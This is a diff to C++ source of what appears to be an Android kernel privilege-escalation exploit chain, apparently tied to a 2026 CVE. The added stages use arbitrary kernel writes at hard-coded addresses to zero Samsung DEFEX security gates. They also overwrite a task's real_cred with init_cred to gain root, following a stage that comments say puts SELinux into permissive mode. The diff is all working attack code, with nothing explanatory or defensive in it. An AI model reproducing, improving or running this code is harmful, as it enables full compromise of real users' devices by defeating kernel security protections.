@@ -2458,6 +2458,38 @@ namespace ghostlock::session::backend {
             chain.seccomp_ok = 0;
         }
 
+        /* Arm the victim spin FIRST (so sched_setaffinity/sigprocmask finish),
+         * then clear DEFEX tier1[tgid] while the victim is in pure userspace
+         * spin. Runs on every W2 attempt so retries also re-clear tier1. */
+        template <class M>
+        int32_t w2_arm_and_clear_defex(void *context) {
+            if (!victim::arm_w2_spin(context)) return 0;
+            auto *stage = static_cast<victim::w2_stage_context *>(context);
+            if (stage->victim_dead) return 0;
+
+            constexpr uintptr_t kDefexTier1Base = 0xffffffc00a402538ULL;
+            constexpr uint32_t kDefexTier1Max = 0x8000u;
+            const pid_t tgid = stage->pipes.child();
+            if (tgid > 0 && static_cast<uint32_t>(tgid) <= kDefexTier1Max) {
+                const uintptr_t slot =
+                    kDefexTier1Base + (static_cast<uint64_t>(tgid) << 3);
+                const uintptr_t target = g_exploit_session.addresses.data_alias(slot);
+                if (target) {
+                    pr_info("W1d: clearing DEFEX tier1 slot=0x%016zx (alias=0x%016zx) for tgid=%d\n",
+                            slot, target, tgid);
+                    const auto req = memory::WriteRequest::make(
+                        target, memory::WriteMode::Zero, /*leaf=*/1);
+                    if (!Cve2026_43499Policy::template attack_write<M>(
+                            g_exploit_session, req, "W1d: defex_creds_tier1")) {
+                        pr_warning("W1d: defex_creds_tier1 write failed\n");
+                    } else {
+                        attack::timer_mark("Write 1d complete");
+                    }
+                }
+            }
+            return 1;
+        }
+
         /* Spawn one victim, clear the vivo tag (when built) and write the credential.
          * Retry means the perf leak missed and the chain should respawn. */
         template <class M>
@@ -2625,7 +2657,7 @@ namespace ghostlock::session::backend {
                 victim::verify_w2_stage, &w2_context, 0,
                 have_w2_repair ? &w2_repair : nullptr,
                 "W2: init_cred uid repair",
-                victim::arm_w2_spin);
+                w2_arm_and_clear_defex<M>);
             if (!got_root) {
                 /* the last verify may have re-armed the spin for a retry the
                  * stage is now abandoning: release it before the 'X', or the
@@ -2637,6 +2669,21 @@ namespace ghostlock::session::backend {
                 pr_warning("W2 failed after %u rounds\n",
                            g_exploit_session.profile.w2_attempts());
                 waitpid(pipes.child(), nullptr, WNOHANG);
+                return VictimRound::Failed;
+            }
+            /* Required second write: sync real_cred (+0x830 = task_cred - 8)
+             * with init_cred so current_real_cred() / /proc/<pid>/status / LSM
+             * hooks do not see stale uid=10294. */
+            const uintptr_t real_cred_target =
+                child_task + ghostlock::profile::task_cred_off() - sizeof(uintptr_t);
+            if (!retry_write_stage<M>(
+                    session, "W2: real_cred", real_cred_target, 2,
+                    g_exploit_session.profile.w2_attempts(),
+                    g_exploit_session.profile.w2_settle_us(),
+                    [](void *) -> int32_t { return 1; }, nullptr, 0,
+                    have_w2_repair ? &w2_repair : nullptr,
+                    "W2: init_cred uid repair")) {
+                pr_warning("W2: real_cred write failed\n");
                 return VictimRound::Failed;
             }
             support::run_state::complete("w2a");
@@ -2924,6 +2971,45 @@ namespace ghostlock::session::backend {
                 return;
             }
             attack::timer_mark("Write 1s complete");
+        }
+
+        inline int32_t verify_write_blind(void *) { return 1; }
+
+        /* W1d: clear Samsung DEFEX runtime gates (creds_fast_hash_ready and
+         * global_features_status) when declared by the profile. Runs after W1
+         * (SELinux permissive) and before W2 (cred overwrite) so DEFEX does
+         * not SIGKILL the forged/escalated task or block /data exec. */
+        template <class M>
+        void samsung_defex_stage(ExploitSession &session) {
+            const uintptr_t creds_ready = ghostlock::profile::defex_creds_ready_image();
+            const uintptr_t features = ghostlock::profile::defex_features_image();
+            if (!creds_ready && !features) return;
+
+            auto clear_one = [&](const char *label, uintptr_t image) {
+                if (!image) return;
+                const uintptr_t target = session.addresses.data_alias(image);
+                if (!target) {
+                    pr_warning("%s: alias unresolved; skipping\n", label);
+                    return;
+                }
+                const bool ok = retry_write_stage<M>(
+                    session,
+                    label,
+                    target,
+                    static_cast<int32_t>(memory::WriteMode::Zero),
+                    /*attempts=*/1,
+                    /*settle_usec=*/0,
+                    verify_write_blind,
+                    nullptr,
+                    /*leaf=*/1);
+                if (!ok) {
+                    pr_warning("%s: write failed; continuing\n", label);
+                }
+            };
+
+            clear_one("W1d: defex_creds_ready", creds_ready);
+            clear_one("W1d: defex_features", features);
+            attack::timer_mark("Write 1d complete");
         }
 
         /* Stage: W1 SELinux plus the middleware-specific scratch / resident repair. */
@@ -3453,6 +3539,7 @@ namespace ghostlock::session::backend {
                 break;
         }
         module_sig_stage<M>(session);
+        samsung_defex_stage<M>(session);
 
         /* Second way: W1 (SELinux permissive plus the middleware repair) is the
          * whole backend. Returning Done makes the pipeline stop with
